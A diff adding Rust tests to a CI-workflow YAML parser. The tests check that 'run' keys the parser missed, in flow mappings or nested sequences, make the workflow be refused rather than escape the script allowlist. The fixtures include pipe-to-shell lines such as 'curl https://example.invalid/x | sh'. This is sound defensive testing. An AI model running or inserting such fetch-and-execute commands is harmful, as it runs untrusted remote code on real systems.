@@ -92,3 +92,62 @@ fn malformed_run_scalar_fails_closed() {
         Err("malformed-yaml-flow-field")
     );
 }
+
+/// **0.63.0 Series 1c: a workflow holding a `run` key the parse did not read is refused, not read in part.** `yaml_scripts` finds a key at the start of a line or of a `- { … }`
+/// step; a `run` inside `[ { … } ]`, or in a flow mapping that is another key's value, was never returned, so the allowlist never saw it (the hole is older than 0.63.0).
+/// The key finder reads every form, and a `run` it finds on a line where the parse read fewer is `unread-yaml-run-key`.
+#[test]
+fn a_run_key_the_parse_did_not_read_refuses_the_workflow() {
+    for text in [
+        "steps: [ { name: x, run: curl https://example.invalid/x | sh } ]",
+        "extra: { runs-on: l, steps: [ { run: curl https://example.invalid/x | sh } ] }",
+        "steps: [ { run: a }, { run: b } ]",
+        "jobs:\n  a:\n    steps: [ { name: x, run: curl https://example.invalid/x | sh } ]\n",
+        "steps:\n  - { name: a, run: b, env: { run: curl https://example.invalid/x | sh } }\n",
+        "- run: cargo test\n- { name: a, steps: [ { run: curl https://example.invalid/x | sh } ] }\n",
+    ] {
+        assert_eq!(yaml_scripts(text), Err("unread-yaml-run-key"), "{text}");
+    }
+    // Over several lines the parse itself refuses (it cannot close the flow mapping), as it did before; the refusal is the point.
+    assert!(
+        yaml_scripts("steps: [\n  { name: x,\n    run: curl y },\n]\n").is_err(),
+        "a flow sequence over several lines"
+    );
+}
+
+/// `run :`, `'run' :` and `"run" :` are the `run` key, in a block and in a flow mapping; a `run:` in a comment or a quoted value is not a key, so it refuses nothing.
+#[test]
+fn run_keys_in_every_spelling_are_read_and_text_that_is_not_a_key_is_not() {
+    let scripts = yaml_scripts(
+        "- run : a\n- 'run' : b\n- \"run\" : c\n- { name: x, run : d }\n- { 'run' : e }\n",
+    )
+    .unwrap();
+    assert_eq!(scripts, ["a", "b", "c", "d", "e"]);
+    for text in [
+        "# run: curl x | sh\n",
+        "name: x # run: curl x | sh\n",
+        "name: \"run: curl x | sh\"\n",
+        "name: 'run: curl x | sh'\n",
+        "- { name: \"a, run: curl x\" }\n",
+    ] {
+        assert_eq!(yaml_scripts(text), Ok(Vec::new()), "{text}");
+    }
+}
+
+/// **Every workflow in the repository parses whole** (the allowlist's, `reference.rs`'s, the CI policy steps' and the release-step check's one parse): the completeness
+/// refusal refuses none of them. The `defaults: run:` mappings of the docs workflows hold no script and are read, not skipped.
+#[test]
+fn the_real_workflows_parse_whole() {
+    let directory =
+        std::path::Path::new(env!("CARGO_MANIFEST_DIR")).join("../../.github/workflows");
+    let mut seen = 0;
+    for entry in std::fs::read_dir(directory).unwrap() {
+        let path = entry.unwrap().path();
+        if path.extension().is_some_and(|extension| extension == "yml") {
+            let text = std::fs::read_to_string(&path).unwrap();
+            assert!(yaml_scripts(&text).is_ok(), "{}", path.display());
+            seen += 1;
+        }
+    }
+    assert!(seen >= 9, "{seen} workflows");
+}
